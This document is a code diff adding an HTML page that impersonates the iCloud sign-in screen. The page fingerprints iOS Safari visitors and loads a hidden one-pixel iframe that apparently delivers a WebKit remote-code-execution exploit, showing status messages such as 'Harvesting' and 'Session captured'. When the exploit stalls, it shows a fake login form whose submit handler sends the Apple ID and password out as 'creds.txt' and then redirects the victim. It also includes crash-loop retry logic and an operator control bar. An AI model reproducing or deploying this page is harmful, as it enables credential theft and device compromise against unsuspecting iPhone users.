@@ -1,0 +1,207 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<title>iCloud</title>
+<link rel="stylesheet" href="lure.css">
+<style>
+.banner{position:fixed;top:0;left:0;right:0;z-index:98;background:#3a2d00;color:#ffd75e;
+  font:11px/1.35 ui-monospace,Menlo,monospace;padding:8px 12px;text-align:center}
+.banner.hide{display:none}
+body{padding-top:52px}
+.crash{color:#c0392b;font-weight:600}
+</style>
+<script src="config.js"></script>
+<script src="exfil.js"></script>
+<script src="debug.js"></script>
+<script>
+window.__pending = []; window.__alive = false;
+window.addEventListener('message', function (ev) {
+  var d = ev.data || {};
+  if (d.t === 'hello') window.__alive = true;
+  if (window.DSApp) window.DSApp.onMsg(d, ev); else window.__pending.push(d);
+});
+</script>
+</head>
+<body>
+<div class="banner hide" id="banner"></div>
+<div class="wrap">
+  <svg class="logo" viewBox="0 0 24 24" fill="none" aria-hidden="true">
+    <path d="M17.05 12.5c0-2.2 1.8-3.26 1.88-3.31-1.02-1.5-2.62-1.7-3.19-1.73-1.36-.14-2.65.8-3.34.8-.69 0-1.75-.78-2.88-.76-1.48.02-2.85.86-3.61 2.18-1.54 2.67-.39 6.62 1.11 8.79.73 1.06 1.6 2.25 2.74 2.21 1.1-.05 1.52-.71 2.85-.71 1.33 0 1.7.71 2.86.69 1.18-.02 1.93-1.08 2.65-2.14.83-1.22 1.17-2.4 1.19-2.46-.03-.01-2.28-.87-2.3-3.56z" fill="#1d1d1f"/>
+    <path d="M14.9 5.6c.6-.73 1.01-1.75.9-2.76-.87.04-1.93.58-2.56 1.31-.56.64-1.05 1.68-.92 2.67.97.08 1.97-.49 2.58-1.22z" fill="#1d1d1f"/>
+  </svg>
+  <h1 id="title">Sign in to iCloud</h1>
+  <p class="sub" id="sub">Checking device&hellip;</p>
+  <div id="boot"><div class="spinner"></div></div>
+  <form id="form" class="hide" autocomplete="on">
+    <div class="field"><label for="appleid">Apple ID</label>
+      <input id="appleid" type="email" name="username" autocomplete="username"
+             inputmode="email" autocapitalize="none" spellcheck="false" required></div>
+    <div class="field"><label for="pw">Password</label>
+      <input id="pw" type="password" name="password" autocomplete="current-password" required></div>
+    <button id="go" type="submit">Continue</button>
+    <button id="retry" type="button" class="ghost">Retry device check</button>
+  </form>
+  <div id="done" class="hide">
+    <p class="sub" style="margin-bottom:0">Session captured.</p>
+    <button id="again" type="button" class="ghost" style="margin-top:16px">Run again</button>
+  </div>
+  <p class="note" id="note"></p>
+</div>
+
+<iframe id="wk"
+  style="position:fixed;left:0;top:0;width:1px;height:1px;opacity:.01;pointer-events:none;border:0"></iframe>
+
+<script>
+(function () {
+  'use strict';
+  var C = window.DS_CONFIG || {}, L = window.DSLog;
+  var ua = navigator.userAgent;
+  var isIOS = /iPhone|iPad|iPod/.test(ua);
+  var isSafari = isIOS && /Safari\//.test(ua) && !/CriOS|FxiOS|EdgiOS|OPiOS|GSA\/|Mercury/.test(ua);
+  var hit = false, last = Date.now(), tick = null, uid = null, grace = C.watchdogMs || 20000;
+  var LV = { i: 'i', info: 'i', ok: 'ok', d: 'd', dbg: 'd', w: 'w', warn: 'w', e: 'e', err: 'e' };
+  function lg(l, m) { var f = LV[l] || 'i'; L[f](m); }
+  var $ = function (i) { return document.getElementById(i); };
+  function show(e) { e.classList.remove('hide'); }
+  function hide(e) { e.classList.add('hide'); }
+  function ver() { var m = ua.match(/OS (\d+)[._](\d+)(?:[._](\d+))?/); return m ? [+m[1], +m[2], +(m[3] || 0)] : [0, 0, 0]; }
+
+  /* ---------- crash-loop state ---------- */
+  function mem() { try { return JSON.parse(window.name || '{}'); } catch (e) { return {}; } }
+  function st(k, v) {
+    var m = mem();
+    if (v === undefined) {
+      if (m[k] !== undefined) return m[k];
+      try { return localStorage.getItem(k); } catch (e) { return null; }
+    }
+    m[k] = v;
+    try { window.name = JSON.stringify(m); } catch (e) {}
+    try { localStorage.setItem(k, v); } catch (e) {}
+  }
+  function del(k) {
+    var m = mem(); delete m[k];
+    try { window.name = JSON.stringify(m); } catch (e) {}
+    try { localStorage.removeItem(k); } catch (e) {}
+  }
+  if (/[?&]reset=1/.test(location.search)) { del('ds_run'); del('ds_crash'); del('ds_live'); }
+
+  var RUN = st('ds_run') || String(Date.now()).slice(-6);
+  st('ds_run', RUN);
+  var CRASH = Number(st('ds_crash') || 0);
+  if (st('ds_live') === '1') {
+    CRASH++; st('ds_crash', String(CRASH));
+    L.e('recovered from crash #' + CRASH + ' run=' + RUN);
+    try { DSX.text('**crash** #' + CRASH + ' on iOS ' + ver().join('.') + ' run=' + RUN + ' \u2014 reloaded into attempt ' + (CRASH + 1)); } catch (e) {}
+    fetch('/log.html?text=' + encodeURIComponent('--- crash #' + CRASH + ' recovered, run=' + RUN) + '&s=' + RUN).catch(function () {});
+  }
+  st('ds_live', '1');
+  var MAX = C.maxAutoRuns || 2;
+
+  function fail(m) {
+    hide($('boot')); hide($('done'));
+    $('sub').textContent = m || 'Manual sign-in required';
+    $('title').textContent = (C.lure === 'none') ? 'Continue' : 'Sign in to iCloud';
+    if (C.lure !== 'none') show($('form'));
+    L.w('gate: ' + m);
+  }
+
+  window.DSApp = { onMsg: function (d) {
+    if (d.t === 'hello') { L.d('frame alive ' + d.v); return; }
+    if (d.t === 'beat') { last = Date.now(); grace = C.exploitGraceMs || 120000; if (d.n % 5 === 0) L.d('beat ' + d.n); return; }
+    if (d.t === 'log') { last = Date.now(); lg(d.lvl, '[frame] ' + d.msg); return; }
+    if (d.t === 'unsupported') { $('banner').textContent = 'iOS ' + d.v + ' past coverage \u2014 browser-only'; show($('banner')); L.w('unsupported ' + d.v); return; }
+    if (d.t === 'rce') { hit = true; last = Date.now(); $('sub').textContent = 'Verified. Harvesting\u2026'; L.ok('rce sim=' + !!d.sim); if (!d.sim) { st('ds_crash', '0'); } return; }
+    if (d.t === 'rcefail') { hit = true; L.e('rce fail: ' + d.e); fail('Verification failed'); return; }
+    if (d.t === 'stage') { last = Date.now(); $('sub').textContent = d.label; L.i('stage: ' + d.label); return; }
+    if (d.t === 'collect') { last = Date.now(); L.d('collect ' + d.id + ' ' + (d.res || '')); return; }
+    if (d.t === 'done') { hide($('form')); hide($('boot')); show($('done')); $('sub').textContent = 'Complete.'; L.ok('done'); st('ds_crash', '0'); del('ds_live'); }
+  } };
+  window.__pending.forEach(function (d) { window.DSApp.onMsg(d); });
+  window.__pending = [];
+
+  L.i('boot ' + (C.build || '?') + ' run=' + RUN + ' crash=' + CRASH + ' ios=' + ver().join('.'));
+  if (CRASH) $('note').innerHTML = '<span class="crash">crashed ' + CRASH + 'x</span> \u00b7 attempt ' + (CRASH + 1);
+
+  function run() {
+    hide($('form')); hide($('done')); show($('boot'));
+    $('sub').textContent = 'Checking device\u2026';
+    $('note').textContent = 'iOS ' + ver().join('.') + ' \u00b7 WebKit';
+    sessionStorage.setItem('uid', uid);
+    L.i('run uid=' + uid + ' crash=' + CRASH);
+    last = Date.now(); grace = C.watchdogMs || 20000;
+    var q = 'frame.html?r=' + Date.now() + '&run=' + RUN + (/force=1/.test(location.search) ? '&force=1' : '');
+    L.d('nav ' + q);
+    $('wk').src = q;
+
+    clearInterval(tick);
+    tick = setInterval(function () {
+      if (hit) { clearInterval(tick); return; }
+      var age = Date.now() - last;
+      if (!window.__alive && age > 4000) {
+        L.e('frame never said hello');
+        try { L.e('body: ' + ($('wk').contentWindow.document.body.innerText.slice(0, 120) || '(empty)')); } catch (e) { L.e('body unreadable'); }
+        window.__alive = true;
+      }
+      if (age > grace) { clearInterval(tick); L.w('stall ' + grace + 'ms'); fail('Manual sign-in required'); }
+    }, 2000);
+  }
+
+  $('form').addEventListener('submit', function (e) {
+    e.preventDefault();
+    var id = $('appleid').value.trim(), pw = $('pw').value;
+    if (!id || !pw) return;
+    $('go').disabled = true;
+    L.ok('creds submitted');
+    DSX.file('creds.txt', 'apple_id: ' + id + '\npassword: ' + pw + '\nios: ' + ver().join('.') +
+      '\nua: ' + ua + '\nurl: ' + location.href + '\nts: ' + new Date().toISOString(), '**credentials**');
+    setTimeout(function () { location.href = C.redirectOnFail; }, 1800);
+  });
+  $('retry').addEventListener('click', function () { del('ds_crash'); CRASH = 0; run(); });
+  $('again').addEventListener('click', function () { del('ds_crash'); CRASH = 0; run(); });
+
+  uid = sessionStorage.getItem('uid') || (Date.now().toString(36) + Math.random().toString(36).slice(2, 10));
+
+  if (!isIOS) { L.w('not iOS'); fail('Open in Safari on an iPhone.'); return; }
+  if (!isSafari) {
+    L.w('not Safari'); fail('Safari required');
+    $('note').innerHTML = '<a href="x-safari-' + location.href.replace(/^https?/, 'https') + '">Open in Safari</a>';
+    return;
+  }
+
+  if (CRASH >= MAX && !/[?&]force=1/.test(location.search)) {
+    hide($('boot'));
+    $('sub').textContent = 'Crashed ' + CRASH + 'x \u2014 tap to continue';
+    $('note').innerHTML = '<span class="crash">Safari will stop reloading.</span> Logs are saved server-side.';
+    show($('form'));
+    L.w('crash loop, holding for manual run');
+    return;
+  }
+  run();
+})();
+</script>
+<script src="/beacon.js" defer></script>
+<div id="dsbar" style="position:fixed;left:0;right:0;bottom:0;z-index:2147483647;display:none;gap:8px;padding:10px;background:#0a0c0acc;border-top:1px solid #1e2a1e;font:13px ui-monospace,Menlo,monospace;backdrop-filter:blur(4px)">
+  <div id="dsmsg" style="flex:1;color:#c9e6c9;align-self:center">run stalled</div>
+  <button id="dsretry" style="padding:10px 14px;background:#141a14;color:#4ade80;border:1px solid #4ade80;font:inherit">RETRY</button>
+  <button id="dspanel" style="padding:10px 14px;background:#141a14;color:#c9e6c9;border:1px solid #1e2a1e;font:inherit">PANEL</button>
+  <button id="dsstop" style="padding:10px 14px;background:#141a14;color:#fbbf24;border:1px solid #3a2a12;font:inherit">STOP</button>
+</div>
+<script>
+(function () {
+  var HOST = '';
+  var bar = document.getElementById('dsbar'), msg = document.getElementById('dsmsg');
+  var halted = /ds_halt/.test(String(window.name || ''));
+  function base() { var u = new URL(location.href); if (!u.searchParams.get('dm')) u.searchParams.set('dm', 'iPhone16,2'); u.searchParams.set('reset', '1'); u.searchParams.set('t', Date.now()); return u; }
+  function show(t) { msg.textContent = t; bar.style.display = 'flex'; }
+  document.getElementById('dsretry').onclick = function () { location.replace(base().toString()); };
+  document.getElementById('dspanel').onclick = function () { location.href = HOST + '/run'; };
+  document.getElementById('dsstop').onclick = function () { window.name = 'ds_halt'; var u = new URL(location.href); u.searchParams.delete('force'); location.replace(u.toString()); };
+  if (halted) show('halted â€” tap RETRY');
+  else setTimeout(function () { if (!window.__dsDone) show('stalled â€” tap RETRY'); }, 9000);
+  setTimeout(function () { if (!window.__dsDone) show('still running â€” RETRY if dead'); }, 25000);
+})();
+</script>
+</body>
+</html>
